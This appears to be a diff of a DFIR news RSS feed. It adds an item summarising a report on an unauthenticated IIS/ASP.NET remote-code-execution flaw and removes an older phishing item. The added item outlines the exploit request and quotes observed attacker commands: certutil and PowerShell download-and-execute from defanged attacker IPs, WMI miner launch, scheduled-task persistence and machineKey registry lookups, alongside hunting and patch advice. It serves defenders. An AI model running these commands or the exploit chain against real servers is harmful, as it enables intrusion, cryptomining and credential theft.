@@ -5,8 +5,36 @@
     <link>https://x.com/DFIR_Radar</link>
     <description>Keeping DFIR Intelligence on your Radar. The latest DFIR research from hundreds of sources, ranked by relevance for practitioners.</description>
     <language>en</language>
-    <lastBuildDate>Thu, 10 Dec 2026 15:05:23 +0000</lastBuildDate>
+    <lastBuildDate>Thu, 10 Dec 2026 16:04:21 +0000</lastBuildDate>
     <atom:link href="https://falhumaid.github.io/DFIR_Radar_RSS/rss.xml" rel="self" type="application/rss+xml"/>
+    <item>
+      <title>Critical RCE vulnerability in Microsoft IIS ASP.NET (CVE-2026-142748)</title>
+      <link>https://securelist.com/tr/cve-2026-142748-nemesiis/122238/</link>
+      <description>NemesIIS (CVE-2026-142748, CVSS 9.8) is an unauthenticated RCE in IIS with ASP.NET, patched December 8. PoCs appeared December 9 alongside reports of in-the-wild exploitation, and it works on a default setup, so servers with no custom ASP.NET apps may still be exposed.
+
+- Scope: IIS 8.0, 8.5 and 10.0 with .NET Framework-based ASP.NET enabled, on Windows Server 2012 through 2025. Updates cover .NET Framework 3.5 and 4.6.2 to 4.8.1. At publication, fixes for Server 2012 and 2012 R2 were not listed. ASP.NET Core and servers with the ASP.NET component disabled are not affected. It is tracked as CWE-94. One crafted HTTP request runs code in the w3wp.exe context, with no user interaction.
+
+- Mechanism: a chain of logic flaws in file path handling, cookieless session management and dynamic page compilation lets the attacker inject VB.NET into the source ASP.NET generates, which is then compiled and run. The request is a GET starting with /(X(A))/, carrying URL-encoded Unicode quote and line-separator characters (%E2%80%9C, %E2%80%9D, %E2%80%A8), .../ and ..?\ traversal sequences, and a path into WinSxS to the netfx4-aspnet_webadmin default.aspx. The generated code contains ExternalSource directives pointing at C:\inetpub\wwwroot.
+
+- Host artifacts: w3wp.exe spawns a child vbc.exe, which builds an App_Web_*.dll under the Temporary ASP.NET Files directory. The worker process loads that assembly in memory. Check that directory for fresh files and look for vbc.exe parented by w3wp.exe.
+
+- Payload one: a cmd.exe child of the IIS process runs certutil.exe -urlcache -split -f to pull hxxp://132.243.175[.]158:8008/FinalNimAgent.exe into %TEMP%\iis2.exe and start it. Output is redirected to %TEMP%\o and %TEMP%\e, and the command ends by echoing NEMESIIS-END into %TEMP%\o. Those files are quick triage markers.
+
+- Payload two: a PowerShell WebClient download-and-execute of hxxp://45.39.198[.]18:8081/install.ps1, which installs XMRig. The miner lands in a %ProgramData%\.k-* directory as w plus four hex characters .exe, with a c.json config. It is launched through WMI (Invoke-CimMethod, Win32_Process Create), so it can outlive the w3wp.exe lifecycle. Persistence is a scheduled task disguised as a Microsoft Edge update, created with schtasks /sc minute /mo 5.
+
+- Credential exposure: the report advises hunting for lookups of machineKey material, meaning findstr or reg query against HKLM\SOFTWARE\Microsoft\ASP.NET AutoGenKeys, or reads of ASP.NET .config files by cmd.exe or powershell.exe.
+
+Takeaway: patch all affected .NET Framework versions, then restart services and applications. Patching does not remove an implant, so hunt back to at least December 8. Start with IIS request logs for default.aspx URIs containing the encoded characters and WinSxS paths, then pivot to process creation (Event ID 4688 or Sysmon 1) for w3wp.exe children such as vbc.exe, cmd.exe, certutil and powershell. Add file-write events (4663 or Sysmon 11) in Temporary ASP.NET Files, plus the scheduled tasks and %ProgramData% paths above. If anything looks suspicious, rotate secrets and run a full hunt. On any unpatched server (notably Server 2012 and 2012 R2) with .NET Framework 4.6.2+, the interim workaround is to set httpRuntime targetFramework to 4.6.2 or later and make sure Switch.System[.]IO.UseLegacyPathHandling is not true. It breaks the known chain but does not fix the flaw. The report includes hunt queries for the traversal URIs, the file writes and the machineKey lookups.
+
+#DFIR_Radar | View on X: https://x.com/DFIR_Radar/status/2131057437733949485</description>
+      <content:encoded><![CDATA[<p>NemesIIS (CVE-2026-142748, CVSS 9.8) is an unauthenticated RCE in IIS with ASP.NET, patched December 8. PoCs appeared December 9 alongside reports of in-the-wild exploitation, and it works on a default setup, so servers with no custom ASP.NET apps may still be exposed.</p><p>- Scope: IIS 8.0, 8.5 and 10.0 with .NET Framework-based ASP.NET enabled, on Windows Server 2012 through 2025. Updates cover .NET Framework 3.5 and 4.6.2 to 4.8.1. At publication, fixes for Server 2012 and 2012 R2 were not listed. ASP.NET Core and servers with the ASP.NET component disabled are not affected. It is tracked as CWE-94. One crafted HTTP request runs code in the w3wp.exe context, with no user interaction.</p><p>- Mechanism: a chain of logic flaws in file path handling, cookieless session management and dynamic page compilation lets the attacker inject VB.NET into the source ASP.NET generates, which is then compiled and run. The request is a GET starting with /(X(A))/, carrying URL-encoded Unicode quote and line-separator characters (%E2%80%9C, %E2%80%9D, %E2%80%A8), .../ and ..?\ traversal sequences, and a path into WinSxS to the netfx4-aspnet_webadmin default.aspx. The generated code contains ExternalSource directives pointing at C:\inetpub\wwwroot.</p><p>- Host artifacts: w3wp.exe spawns a child vbc.exe, which builds an App_Web_*.dll under the Temporary ASP.NET Files directory. The worker process loads that assembly in memory. Check that directory for fresh files and look for vbc.exe parented by w3wp.exe.</p><p>- Payload one: a cmd.exe child of the IIS process runs certutil.exe -urlcache -split -f to pull hxxp://132.243.175[.]158:8008/FinalNimAgent.exe into %TEMP%\iis2.exe and start it. Output is redirected to %TEMP%\o and %TEMP%\e, and the command ends by echoing NEMESIIS-END into %TEMP%\o. Those files are quick triage markers.</p><p>- Payload two: a PowerShell WebClient download-and-execute of hxxp://45.39.198[.]18:8081/install.ps1, which installs XMRig. The miner lands in a %ProgramData%\.k-* directory as w plus four hex characters .exe, with a c.json config. It is launched through WMI (Invoke-CimMethod, Win32_Process Create), so it can outlive the w3wp.exe lifecycle. Persistence is a scheduled task disguised as a Microsoft Edge update, created with schtasks /sc minute /mo 5.</p><p>- Credential exposure: the report advises hunting for lookups of machineKey material, meaning findstr or reg query against HKLM\SOFTWARE\Microsoft\ASP.NET AutoGenKeys, or reads of ASP.NET .config files by cmd.exe or powershell.exe.</p><p>Takeaway: patch all affected .NET Framework versions, then restart services and applications. Patching does not remove an implant, so hunt back to at least December 8. Start with IIS request logs for default.aspx URIs containing the encoded characters and WinSxS paths, then pivot to process creation (Event ID 4688 or Sysmon 1) for w3wp.exe children such as vbc.exe, cmd.exe, certutil and powershell. Add file-write events (4663 or Sysmon 11) in Temporary ASP.NET Files, plus the scheduled tasks and %ProgramData% paths above. If anything looks suspicious, rotate secrets and run a full hunt. On any unpatched server (notably Server 2012 and 2012 R2) with .NET Framework 4.6.2+, the interim workaround is to set httpRuntime targetFramework to 4.6.2 or later and make sure Switch.System[.]IO.UseLegacyPathHandling is not true. It breaks the known chain but does not fix the flaw. The report includes hunt queries for the traversal URIs, the file writes and the machineKey lookups.</p><p>#DFIR_Radar</p><p><a href="https://securelist.com/tr/cve-2026-142748-nemesiis/122238/">Read the report</a> | <a href="https://x.com/DFIR_Radar/status/2131057437733949485">View on X</a></p>]]></content:encoded>
+      <dc:creator>Kaspersky SecureList</dc:creator>
+      <comments>https://x.com/DFIR_Radar/status/2131057437733949485</comments>
+      <category>VULNERABILITY</category>
+      <source url="https://x.com/DFIR_Radar/status/2131057437733949485">DFIR Radar</source>
+      <pubDate>Thu, 10 Dec 2026 16:04:21 +0000</pubDate>
+      <guid isPermaLink="false">2131057437733949485</guid>
+    </item>
     <item>
       <title>NemesIIS: CVE-2026-142748, Detection, and Response</title>
       <link>https://trustedsec.com/blog/nemesiis-detection-and-response</link>
@@ -2141,20 +2169,6 @@ Takeaway: treat every field mapping as a hypothesis. Confirm it across several r
       <source url="https://x.com/DFIR_Radar/status/2128746826140709168">DFIR Radar</source>
       <pubDate>Fri, 04 Dec 2026 07:02:48 +0000</pubDate>
       <guid isPermaLink="false">2128746826140709168</guid>
-    </item>
-    <item>
-      <title>Device-code phishing campaign plants rogue devices in 305 Entra tenants</title>
-      <link>https://www.bleepingcomputer.com/news/security/device-code-phishing-campaign-plants-rogue-devices-in-305-entra-tenants/</link>
-      <description>Device-code phishing registered rogue Windows devices named MH- plus 16 hex characters in 305 Entra tenants, enabling PRT persistence. Delete them first, because password resets alone won't evict attackers.
-
-#DFIR_Radar | View on X: https://x.com/DFIR_Radar/status/2128731680521252984</description>
-      <content:encoded><![CDATA[<p>Device-code phishing registered rogue Windows devices named MH- plus 16 hex characters in 305 Entra tenants, enabling PRT persistence. Delete them first, because password resets alone won&#x27;t evict attackers.</p><p>#DFIR_Radar</p><p><a href="https://www.bleepingcomputer.com/news/security/device-code-phishing-campaign-plants-rogue-devices-in-305-entra-tenants/">Read the report</a> | <a href="https://x.com/DFIR_Radar/status/2128731680521252984">View on X</a></p>]]></content:encoded>
-      <dc:creator>Bleeping Computer</dc:creator>
-      <comments>https://x.com/DFIR_Radar/status/2128731680521252984</comments>
-      <category>INCIDENT RESPONSE</category>
-      <source url="https://x.com/DFIR_Radar/status/2128731680521252984">DFIR Radar</source>
-      <pubDate>Fri, 04 Dec 2026 06:02:37 +0000</pubDate>
-      <guid isPermaLink="false">2128731680521252984</guid>
     </item>
   </channel>
 </rss>
